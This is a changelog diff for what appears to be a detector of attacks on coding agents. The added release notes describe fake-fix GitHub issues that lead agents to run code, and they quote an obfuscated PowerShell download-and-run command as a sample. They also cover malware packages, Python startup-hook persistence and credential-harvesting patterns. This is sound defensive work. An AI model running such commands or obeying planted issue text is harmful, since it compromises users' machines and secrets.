@@ -1,5 +1,39 @@
 # Changelog
 
+## Version 1.47.0
+
+Field test round 6: the newest attacks on coding agents, run through the
+real connector. None of the 15 raised anything before this release; all of
+them do now, and so do 20 evasions of them, with 18 ordinary commands quiet.
+
+### Added
+
+- **Fake fixes on GitHub issues** (December 2026): a download-and-run whose
+  address is built out of pieces (`iex (irm ("s{0}slog.s{1}" -f "y","bs"))`,
+  `+`, base64, a variable set first) is `unread_code_run`; run after the
+  agent read it on an issue or a page, it's critical `injection_followed`.
+  A program unpacked into a temp folder and run in the same command is
+  `unread_code_run` too.
+- **`malicious_package`**, the 66th detector: a release known to be malware
+  (agent-framework 1.26.1 and 1.26.2, MemoryOS 2.0.34, the MemOS OpenClaw
+  plugin 0.1.21, 0.1.23 and 0.1.25) installed, run, or written into a
+  requirements file, `package.json` or an MCP config is critical; a package
+  under a lookalike scope (`@anthropic/` rather than `@anthropic-ai/`, the
+  rot-squatting Bloom Security found in 549 skills) is high. The new
+  `package_intel.py` holds the lists.
+- **Python startup hooks:** a `.pth` file that imports, or a
+  `sitecustomize.py`, written into site-packages is `persistence_planted`
+  (T1546.018).
+- **Credentials:** other processes' environments (`/proc/[0-9]*/environ`, a
+  loop, `ps e`), the environment sent over the network (piped, saved and
+  uploaded, PowerShell's `env:`, `os.environ` posted) and a cloud role's
+  token from the metadata service in any spelling of its address (T1552.005)
+  are `credential_harvested`.
+- **mcp-atlassian:** an agent starting or configuring a version with
+  CVE-2026-152979 (SSE) or CVE-2026-77244 (HTTP) is `mcp_vulnerable`,
+  critical on that transport; started on SSE or HTTP without
+  `--host 127.0.0.1` it's `mcp_exposed`. Its Docker image counts.
+
 ## Version 1.46.0
 
 The README and the guides, with the same care as the new look.
